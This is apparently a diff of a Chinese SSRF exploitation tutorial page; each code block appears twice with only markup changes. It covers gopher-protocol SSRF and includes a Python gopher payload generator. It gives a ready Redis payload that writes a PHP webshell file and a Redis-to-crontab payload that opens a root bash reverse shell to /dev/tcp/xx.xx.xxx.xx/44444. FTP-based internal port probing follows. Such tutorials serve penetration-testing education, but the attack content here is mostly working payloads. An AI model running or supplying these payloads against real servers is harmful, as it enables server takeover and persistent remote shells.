-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs plain">//url编码前的内容<br>gopher://192.168.47.244:80/_GET /b.php?q=1 HTTP/1.1 <br>Host: 192.168.47.244<br>//url编码后的内容<br>gopher://192.168.47.244:80/_GET%20/b.php%3Fq%3D1%20HTTP/1.1%0D%0AHost%3A%20192.168.47.244%0D%0A%0D%0A<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">//url编码前的内容</span><br><span class="line">gopher://192.168.47.244:80/_GET /b.php?q=1 HTTP/1.1 </span><br><span class="line">Host: 192.168.47.244</span><br><span class="line">//url编码后的内容</span><br><span class="line">gopher://192.168.47.244:80/_GET%20/b.php%3Fq%3D1%20HTTP/1.1%0D%0AHost%3A%20192.168.47.244%0D%0A%0D%0A</span><br></pre></td></tr></table></figure></div>
 
 <h3 id="4-4-2-gopher-发送-POST-数据包"><a href="#4-4-2-gopher-发送-POST-数据包" class="headerlink" title="4.4.2 gopher 发送 POST 数据包"></a>4.4.2 gopher 发送 POST 数据包</h3><p>通过gopher发送post请求，请求数据包内容如下：</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><code class="hljs plain">POST /b.php?q=1 HTTP/1.1<br>Host: 192.168.47.244<br>Content-Type: application/x-www-form-urlencoded<br>Content-Length: 8<br><br>q=Myname<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">POST /b.php?q=1 HTTP/1.1</span><br><span class="line">Host: 192.168.47.244</span><br><span class="line">Content-Type: application/x-www-form-urlencoded</span><br><span class="line">Content-Length: 8</span><br><span class="line"></span><br><span class="line">q=Myname</span><br></pre></td></tr></table></figure></div>
 
 <p>gopher发送post请求</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><code class="hljs plain">//url编码前的内容<br>gopher://192.168.47.244:80/_POST /b.php?q=1 HTTP/1.1<br>Host: 192.168.47.244<br>Content-Type: application/x-www-form-urlencoded<br>Content-Length: 8<br><br>q=Myname<br><br>//url编码后的内容<br>gopher://192.168.47.244:80/_POST%20/b.php%3Fq%3D1%20HTTP/1.1%0D%0AHost%3A%20192.168.47.244%0D%0AContent-Type%3A%20application/x-www-form-urlencoded%0D%0AContent-Length%3A%208%0D%0A%0D%0Aq%3DMyname<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">//url编码前的内容</span><br><span class="line">gopher://192.168.47.244:80/_POST /b.php?q=1 HTTP/1.1</span><br><span class="line">Host: 192.168.47.244</span><br><span class="line">Content-Type: application/x-www-form-urlencoded</span><br><span class="line">Content-Length: 8</span><br><span class="line"></span><br><span class="line">q=Myname</span><br><span class="line"></span><br><span class="line">//url编码后的内容</span><br><span class="line">gopher://192.168.47.244:80/_POST%20/b.php%3Fq%3D1%20HTTP/1.1%0D%0AHost%3A%20192.168.47.244%0D%0AContent-Type%3A%20application/x-www-form-urlencoded%0D%0AContent-Length%3A%208%0D%0A%0D%0Aq%3DMyname</span><br></pre></td></tr></table></figure></div>
 
 <h3 id="4-4-3-Gopher-Payload-生成脚本"><a href="#4-4-3-Gopher-Payload-生成脚本" class="headerlink" title="4.4.3 Gopher Payload 生成脚本"></a>4.4.3 Gopher Payload 生成脚本</h3><p>以下 Python 脚本可以自动将原始 HTTP 请求（GET&#x2F;POST）转换为 Gopher 协议 Payload。使用时，只需将 BurpSuite 等工具抓取的原始数据包粘贴到脚本中运行即可。</p>
-<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br></pre></td><td class="code"><pre><code class="hljs python"><span class="hljs-keyword">import</span> urllib.parse<br><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">generate_gopher_payload</span>(<span class="hljs-params">raw_request, target_ip, target_port</span>):<br>    <span class="hljs-string">&quot;&quot;&quot;</span><br><span class="hljs-string">    将原始 HTTP 请求转换为 Gopher Payload</span><br><span class="hljs-string">    :param raw_request: 原始 HTTP 请求字符串</span><br><span class="hljs-string">    :param target_ip: 目标 IP</span><br><span class="hljs-string">    :param target_port: 目标端口</span><br><span class="hljs-string">    :return: 完整的 gopher URL</span><br><span class="hljs-string">    &quot;&quot;&quot;</span><br>    <span class="hljs-comment"># 1. URL 编码所有字符（包括特殊字符）</span><br>    <span class="hljs-comment"># Gopher 协议要求所有字符都要进行 URL 编码</span><br>    <span class="hljs-comment"># 注意：换行符 \r\n 必须被编码为 %0D%0A</span><br>    <br>    <span class="hljs-comment"># 替换换行符为 \r\n (以防复制粘贴时格式丢失)</span><br>    <span class="hljs-keyword">if</span> <span class="hljs-string">&#x27;\r\n&#x27;</span> <span class="hljs-keyword">not</span> <span class="hljs-keyword">in</span> raw_request <span class="hljs-keyword">and</span> <span class="hljs-string">&#x27;\n&#x27;</span> <span class="hljs-keyword">in</span> raw_request:<br>        raw_request = raw_request.replace(<span class="hljs-string">&#x27;\n&#x27;</span>, <span class="hljs-string">&#x27;\r\n&#x27;</span>)<br><br>    <span class="hljs-comment"># 对 payload 进行二次 URL 编码</span><br>    <span class="hljs-comment"># 第一次编码是将字符转换为 %XX 格式，用于构建符合 Gopher 协议的数据包</span><br>    encoded_request = urllib.parse.quote(raw_request, safe=<span class="hljs-string">&#x27;&#x27;</span>)<br>    <br>    <span class="hljs-comment"># 二次编码：因为 Gopher 协议通常通过 URL 传递，浏览器或 curl 会进行一次解码</span><br>    <span class="hljs-comment"># 所以我们需要发送二次编码后的数据，确保到达目标时是正确的 TCP 数据流</span><br>    <span class="hljs-comment"># 这里我们手动将 % 替换为 %25 是一种简单的二次编码方式，或者再次 quote</span><br>    <span class="hljs-comment"># 但通常 Gopher payload 直接作为 content 发送时，一次编码 + _ (下划线) 即可</span><br>    <span class="hljs-comment"># 如果是在 Web 参数中提交（如 ?url=gopher://...），则需要对特殊字符再次编码</span><br>    <br>    <span class="hljs-comment"># 这里的 payload 是标准的 gopher 格式： gopher://ip:port/_data</span><br>    <span class="hljs-comment"># data 部分通常需要 URL 编码。</span><br>    <br>    payload = <span class="hljs-string">&quot;gopher://&#123;&#125;:&#123;&#125;/_&#123;&#125;&quot;</span>.<span class="hljs-built_in">format</span>(target_ip, target_port, encoded_request)<br>    <br>    <span class="hljs-keyword">return</span> payload<br><br><span class="hljs-keyword">if</span> __name__ == <span class="hljs-string">&#x27;__main__&#x27;</span>:<br>    <span class="hljs-comment"># 在这里粘贴原始 HTTP 请求包</span><br>    <span class="hljs-comment"># 注意：</span><br>    <span class="hljs-comment"># 1. 确保 Content-Length 正确（如果是 POST）</span><br>    <span class="hljs-comment"># 2. 保持请求头格式完整</span><br>    raw_http_request = <span class="hljs-string">&quot;&quot;&quot;</span><br><span class="hljs-string">POST /b.php?q=1 HTTP/1.1</span><br><span class="hljs-string">Host: 192.168.47.244</span><br><span class="hljs-string">Content-Type: application/x-www-form-urlencoded</span><br><span class="hljs-string">Content-Length: 8</span><br><span class="hljs-string"></span><br><span class="hljs-string">q=Myname</span><br><span class="hljs-string">&quot;&quot;&quot;</span><br><br>    target_ip = <span class="hljs-string">&quot;127.0.0.1&quot;</span><br>    target_port = <span class="hljs-string">&quot;80&quot;</span><br><br>    <span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;[-] Generating Gopher Payload...&quot;</span>)<br>    gopher_url = generate_gopher_payload(raw_http_request, target_ip, target_port)<br>    <br>    <span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;\n[+] Gopher Payload:&quot;</span>)<br>    <span class="hljs-built_in">print</span>(gopher_url)<br>    <br>    <span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;\n[+] For Curl:&quot;</span>)<br>    <span class="hljs-built_in">print</span>(<span class="hljs-string">&#x27;curl &quot;&#123;&#125;&quot;&#x27;</span>.<span class="hljs-built_in">format</span>(gopher_url))<br>    <br>    <span class="hljs-comment"># 如果通过 Web 参数提交，建议对 payload 部分再进行一次 URL 编码</span><br>    <span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;\n[+] For Web URL Parameter (Double Encoded):&quot;</span>)<br>    web_payload = gopher_url.replace(<span class="hljs-string">&quot;%&quot;</span>, <span class="hljs-string">&quot;%25&quot;</span>)<br>    <span class="hljs-built_in">print</span>(web_payload)<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> urllib.parse</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">generate_gopher_payload</span>(<span class="params">raw_request, target_ip, target_port</span>):</span><br><span class="line">    <span class="string">&quot;&quot;&quot;</span></span><br><span class="line"><span class="string">    将原始 HTTP 请求转换为 Gopher Payload</span></span><br><span class="line"><span class="string">    :param raw_request: 原始 HTTP 请求字符串</span></span><br><span class="line"><span class="string">    :param target_ip: 目标 IP</span></span><br><span class="line"><span class="string">    :param target_port: 目标端口</span></span><br><span class="line"><span class="string">    :return: 完整的 gopher URL</span></span><br><span class="line"><span class="string">    &quot;&quot;&quot;</span></span><br><span class="line">    <span class="comment"># 1. URL 编码所有字符（包括特殊字符）</span></span><br><span class="line">    <span class="comment"># Gopher 协议要求所有字符都要进行 URL 编码</span></span><br><span class="line">    <span class="comment"># 注意：换行符 \r\n 必须被编码为 %0D%0A</span></span><br><span class="line">    </span><br><span class="line">    <span class="comment"># 替换换行符为 \r\n (以防复制粘贴时格式丢失)</span></span><br><span class="line">    <span class="keyword">if</span> <span class="string">&#x27;\r\n&#x27;</span> <span class="keyword">not</span> <span class="keyword">in</span> raw_request <span class="keyword">and</span> <span class="string">&#x27;\n&#x27;</span> <span class="keyword">in</span> raw_request:</span><br><span class="line">        raw_request = raw_request.replace(<span class="string">&#x27;\n&#x27;</span>, <span class="string">&#x27;\r\n&#x27;</span>)</span><br><span class="line"></span><br><span class="line">    <span class="comment"># 对 payload 进行二次 URL 编码</span></span><br><span class="line">    <span class="comment"># 第一次编码是将字符转换为 %XX 格式，用于构建符合 Gopher 协议的数据包</span></span><br><span class="line">    encoded_request = urllib.parse.quote(raw_request, safe=<span class="string">&#x27;&#x27;</span>)</span><br><span class="line">    </span><br><span class="line">    <span class="comment"># 二次编码：因为 Gopher 协议通常通过 URL 传递，浏览器或 curl 会进行一次解码</span></span><br><span class="line">    <span class="comment"># 所以我们需要发送二次编码后的数据，确保到达目标时是正确的 TCP 数据流</span></span><br><span class="line">    <span class="comment"># 这里我们手动将 % 替换为 %25 是一种简单的二次编码方式，或者再次 quote</span></span><br><span class="line">    <span class="comment"># 但通常 Gopher payload 直接作为 content 发送时，一次编码 + _ (下划线) 即可</span></span><br><span class="line">    <span class="comment"># 如果是在 Web 参数中提交（如 ?url=gopher://...），则需要对特殊字符再次编码</span></span><br><span class="line">    </span><br><span class="line">    <span class="comment"># 这里的 payload 是标准的 gopher 格式： gopher://ip:port/_data</span></span><br><span class="line">    <span class="comment"># data 部分通常需要 URL 编码。</span></span><br><span class="line">    </span><br><span class="line">    payload = <span class="string">&quot;gopher://&#123;&#125;:&#123;&#125;/_&#123;&#125;&quot;</span>.<span class="built_in">format</span>(target_ip, target_port, encoded_request)</span><br><span class="line">    </span><br><span class="line">    <span class="keyword">return</span> payload</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> __name__ == <span class="string">&#x27;__main__&#x27;</span>:</span><br><span class="line">    <span class="comment"># 在这里粘贴原始 HTTP 请求包</span></span><br><span class="line">    <span class="comment"># 注意：</span></span><br><span class="line">    <span class="comment"># 1. 确保 Content-Length 正确（如果是 POST）</span></span><br><span class="line">    <span class="comment"># 2. 保持请求头格式完整</span></span><br><span class="line">    raw_http_request = <span class="string">&quot;&quot;&quot;</span></span><br><span class="line"><span class="string">POST /b.php?q=1 HTTP/1.1</span></span><br><span class="line"><span class="string">Host: 192.168.47.244</span></span><br><span class="line"><span class="string">Content-Type: application/x-www-form-urlencoded</span></span><br><span class="line"><span class="string">Content-Length: 8</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">q=Myname</span></span><br><span class="line"><span class="string">&quot;&quot;&quot;</span></span><br><span class="line"></span><br><span class="line">    target_ip = <span class="string">&quot;127.0.0.1&quot;</span></span><br><span class="line">    target_port = <span class="string">&quot;80&quot;</span></span><br><span class="line"></span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;[-] Generating Gopher Payload...&quot;</span>)</span><br><span class="line">    gopher_url = generate_gopher_payload(raw_http_request, target_ip, target_port)</span><br><span class="line">    </span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;\n[+] Gopher Payload:&quot;</span>)</span><br><span class="line">    <span class="built_in">print</span>(gopher_url)</span><br><span class="line">    </span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;\n[+] For Curl:&quot;</span>)</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&#x27;curl &quot;&#123;&#125;&quot;&#x27;</span>.<span class="built_in">format</span>(gopher_url))</span><br><span class="line">    </span><br><span class="line">    <span class="comment"># 如果通过 Web 参数提交，建议对 payload 部分再进行一次 URL 编码</span></span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;\n[+] For Web URL Parameter (Double Encoded):&quot;</span>)</span><br><span class="line">    web_payload = gopher_url.replace(<span class="string">&quot;%&quot;</span>, <span class="string">&quot;%25&quot;</span>)</span><br><span class="line">    <span class="built_in">print</span>(web_payload)</span><br></pre></td></tr></table></figure></div>
 
 
-<h3 id="4-4-4-gopher-利用-redis-写文件"><a href="#4-4-4-gopher-利用-redis-写文件" class="headerlink" title="4.4.4 gopher 利用 redis 写文件"></a>4.4.4 gopher 利用 redis 写文件</h3><p>这里我们主要运用一下项目<a target="_blank" rel="noopener" href="https://github.com/firebroo/sec_tools/tree/master">https://github.com/firebroo/sec_tools/tree/master</a></p>
+<h3 id="4-4-4-gopher-利用-redis-写文件"><a href="#4-4-4-gopher-利用-redis-写文件" class="headerlink" title="4.4.4 gopher 利用 redis 写文件"></a>4.4.4 gopher 利用 redis 写文件</h3><p>这里我们主要运用一下项目<a class="link"   target="_blank" rel="noopener" href="https://github.com/firebroo/sec_tools/tree/master" >https://github.com/firebroo/sec_tools/tree/master<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 <p>redis TCP Stream 数据读取内容编排方式</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><code class="hljs plain">*&lt;参数数量&gt; CR LF<br>$&lt;参数 1 的字节数量&gt; CR LF<br>&lt;参数 1 的数据&gt; CR LF<br>...<br>$&lt;参数 N 的字节数量&gt; CR LF<br>&lt;参数 N 的数据&gt; CR LF<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">*&lt;参数数量&gt; CR LF</span><br><span class="line">$&lt;参数 1 的字节数量&gt; CR LF</span><br><span class="line">&lt;参数 1 的数据&gt; CR LF</span><br><span class="line">...</span><br><span class="line">$&lt;参数 N 的字节数量&gt; CR LF</span><br><span class="line">&lt;参数 N 的数据&gt; CR LF</span><br></pre></td></tr></table></figure></div>
 
 <p>与 dict 协议利用 redis 类似，也是通过 redis 实现写文件的，但是需要将 redis 的命令编写为 TCP Stream 的形式，这部分借助写好的工具脚本即可</p>
 <p>redis.cmd文件为需要执行的redis命令，一行一条命令, e.g.</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><code class="hljs plain"># 刷新缓存<br>flushall<br># 更改 rdb 文件的目录至需要写文件的目录<br>config set dir /tmp<br># 将 rdb 文件名 dbfilename 修改为写入的文件名 webshell.php<br>config set dbfilename webshell.php<br># 写入内容到dbfilename中，如果内容存在过滤或者转义，可以利用 16 进制内容写入<br>set &#x27;webshell&#x27; &#x27;&lt;?php phpinfo();?&gt;&#x27;<br># 保存写入的内容<br>save<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"># 刷新缓存</span><br><span class="line">flushall</span><br><span class="line"># 更改 rdb 文件的目录至需要写文件的目录</span><br><span class="line">config set dir /tmp</span><br><span class="line"># 将 rdb 文件名 dbfilename 修改为写入的文件名 webshell.php</span><br><span class="line">config set dbfilename webshell.php</span><br><span class="line"># 写入内容到dbfilename中，如果内容存在过滤或者转义，可以利用 16 进制内容写入</span><br><span class="line">set &#x27;webshell&#x27; &#x27;&lt;?php phpinfo();?&gt;&#x27;</span><br><span class="line"># 保存写入的内容</span><br><span class="line">save</span><br></pre></td></tr></table></figure></div>
 
 <p>得到的payload</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">%2a%31%0d%0a%24%38%0d%0a%66%6c%75%73%68%61%6c%6c%0d%0a%2a%34%0d%0a%24%36%0d%0a%63%6f%6e%66%69%67%0d%0a%24%33%0d%0a%73%65%74%0d%0a%24%33%0d%0a%64%69%72%0d%0a%24%34%0d%0a%2f%74%6d%70%0d%0a%2a%34%0d%0a%24%36%0d%0a%63%6f%6e%66%69%67%0d%0a%24%33%0d%0a%73%65%74%0d%0a%24%31%30%0d%0a%64%62%66%69%6c%65%6e%61%6d%65%0d%0a%24%39%0d%0a%73%68%65%6c%6c%2e%70%68%70%0d%0a%2a%33%0d%0a%24%33%0d%0a%73%65%74%0d%0a%24%38%0d%0a%77%65%62%73%68%65%6c%6c%0d%0a%24%31%38%0d%0a%3c%3f%70%68%70%20%70%68%70%69%6e%66%6f%28%29%3b%3f%3e%0d%0a%2a%31%0d%0a%24%34%0d%0a%73%61%76%65%0d%0a<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">%2a%31%0d%0a%24%38%0d%0a%66%6c%75%73%68%61%6c%6c%0d%0a%2a%34%0d%0a%24%36%0d%0a%63%6f%6e%66%69%67%0d%0a%24%33%0d%0a%73%65%74%0d%0a%24%33%0d%0a%64%69%72%0d%0a%24%34%0d%0a%2f%74%6d%70%0d%0a%2a%34%0d%0a%24%36%0d%0a%63%6f%6e%66%69%67%0d%0a%24%33%0d%0a%73%65%74%0d%0a%24%31%30%0d%0a%64%62%66%69%6c%65%6e%61%6d%65%0d%0a%24%39%0d%0a%73%68%65%6c%6c%2e%70%68%70%0d%0a%2a%33%0d%0a%24%33%0d%0a%73%65%74%0d%0a%24%38%0d%0a%77%65%62%73%68%65%6c%6c%0d%0a%24%31%38%0d%0a%3c%3f%70%68%70%20%70%68%70%69%6e%66%6f%28%29%3b%3f%3e%0d%0a%2a%31%0d%0a%24%34%0d%0a%73%61%76%65%0d%0a</span><br></pre></td></tr></table></figure></div>
 
 <p>只需要在payload前面加上需要攻击机器的gopher:&#x2F;&#x2F;ip:port&#x2F;_使用curl就行,最终payload</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">gopher://127.0.0.1:6379/_%2a%31%0d%0a%24%38%0d%0a%66%6c%75%73%68%61%6c%6c%0d%0a%2a%34%0d%0a%24%36%0d%0a%63%6f%6e%66%69%67%0d%0a%24%33%0d%0a%73%65%74%0d%0a%24%33%0d%0a%64%69%72%0d%0a%24%34%0d%0a%2f%74%6d%70%0d%0a%2a%34%0d%0a%24%36%0d%0a%63%6f%6e%66%69%67%0d%0a%24%33%0d%0a%73%65%74%0d%0a%24%31%30%0d%0a%64%62%66%69%6c%65%6e%61%6d%65%0d%0a%24%39%0d%0a%73%68%65%6c%6c%2e%70%68%70%0d%0a%2a%33%0d%0a%24%33%0d%0a%73%65%74%0d%0a%24%38%0d%0a%77%65%62%73%68%65%6c%6c%0d%0a%24%31%38%0d%0a%3c%3f%70%68%70%20%70%68%70%69%6e%66%6f%28%29%3b%3f%3e%0d%0a%2a%31%0d%0a%24%34%0d%0a%73%61%76%65%0d%0a<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">gopher://127.0.0.1:6379/_%2a%31%0d%0a%24%38%0d%0a%66%6c%75%73%68%61%6c%6c%0d%0a%2a%34%0d%0a%24%36%0d%0a%63%6f%6e%66%69%67%0d%0a%24%33%0d%0a%73%65%74%0d%0a%24%33%0d%0a%64%69%72%0d%0a%24%34%0d%0a%2f%74%6d%70%0d%0a%2a%34%0d%0a%24%36%0d%0a%63%6f%6e%66%69%67%0d%0a%24%33%0d%0a%73%65%74%0d%0a%24%31%30%0d%0a%64%62%66%69%6c%65%6e%61%6d%65%0d%0a%24%39%0d%0a%73%68%65%6c%6c%2e%70%68%70%0d%0a%2a%33%0d%0a%24%33%0d%0a%73%65%74%0d%0a%24%38%0d%0a%77%65%62%73%68%65%6c%6c%0d%0a%24%31%38%0d%0a%3c%3f%70%68%70%20%70%68%70%69%6e%66%6f%28%29%3b%3f%3e%0d%0a%2a%31%0d%0a%24%34%0d%0a%73%61%76%65%0d%0a</span><br></pre></td></tr></table></figure></div>
 
-<h3 id="4-4-5-gopher-配置定时任务反弹-shell"><a href="#4-4-5-gopher-配置定时任务反弹-shell" class="headerlink" title="4.4.5 gopher 配置定时任务反弹 shell"></a>4.4.5 gopher 配置定时任务反弹 shell</h3><p>运用一下项目<a target="_blank" rel="noopener" href="https://github.com/firebroo/sec_tools/tree/master">https://github.com/firebroo/sec_tools/tree/master</a></p>
+<h3 id="4-4-5-gopher-配置定时任务反弹-shell"><a href="#4-4-5-gopher-配置定时任务反弹-shell" class="headerlink" title="4.4.5 gopher 配置定时任务反弹 shell"></a>4.4.5 gopher 配置定时任务反弹 shell</h3><p>运用一下项目<a class="link"   target="_blank" rel="noopener" href="https://github.com/firebroo/sec_tools/tree/master" >https://github.com/firebroo/sec_tools/tree/master<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 <p>在 redis.cmd 文件输入自己需要执行的命令</p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs bash">flushall<br>config <span class="hljs-built_in">set</span> <span class="hljs-built_in">dir</span> /etc/<br>config <span class="hljs-built_in">set</span> dbfilename crontab<br>config <span class="hljs-built_in">set</span> crontab \n\n* * * * root bash -i &gt;&amp; /dev/tcp/xx.xx.xxx.xx/44444 0&gt;&amp;1 \n\n<br>save<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">flushall</span><br><span class="line">config <span class="built_in">set</span> <span class="built_in">dir</span> /etc/</span><br><span class="line">config <span class="built_in">set</span> dbfilename crontab</span><br><span class="line">config <span class="built_in">set</span> crontab \n\n* * * * root bash -i &gt;&amp; /dev/tcp/xx.xx.xxx.xx/44444 0&gt;&amp;1 \n\n</span><br><span class="line">save</span><br></pre></td></tr></table></figure></div>
 
 <p>得到 tcp 数据流后利用 gopher 协议发送即可。</p>
 <h2 id="4-5-ftp-协议利用"><a href="#4-5-ftp-协议利用" class="headerlink" title="4.5 ftp 协议利用"></a>4.5 ftp 协议利用</h2><p><code>ftp://</code> 协议主要用于探测内网端口或进行文件操作。在 SSRF 中，如果后端支持 FTP 协议（如 PHP 的 <code>curl</code> 扩展），可以利用它来探测内网存活服务或读取 FTP 服务器上的文件。</p>
 <h3 id="4-5-1-内网端口探测"><a href="#4-5-1-内网端口探测" class="headerlink" title="4.5.1 内网端口探测"></a>4.5.1 内网端口探测</h3><p>通过计算响应时间或查看错误信息，可以探测内网主机开放的端口。</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs plain">http://localhost/ssrf.php?url=ftp://127.0.0.1:22<br></code></pre></td></tr></table></figure>
+<div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://localhost/ssrf.php?url=ftp://127.0.0.1:22</span><br></pre></td></tr></table></figure></div>
 
 <h3 id="4-5-2-读取文件与目录列表"><a href="#4-5-2-读取文件与目录列表" class="headerlink" title="4.5.2 读取文件与目录列表"></a>4.5.2 读取文件与目录列表</h3><p>如果内网存在 FTP 服务且允许匿名访问（或已知账号密码），可以读取文件或列出目录。</p>
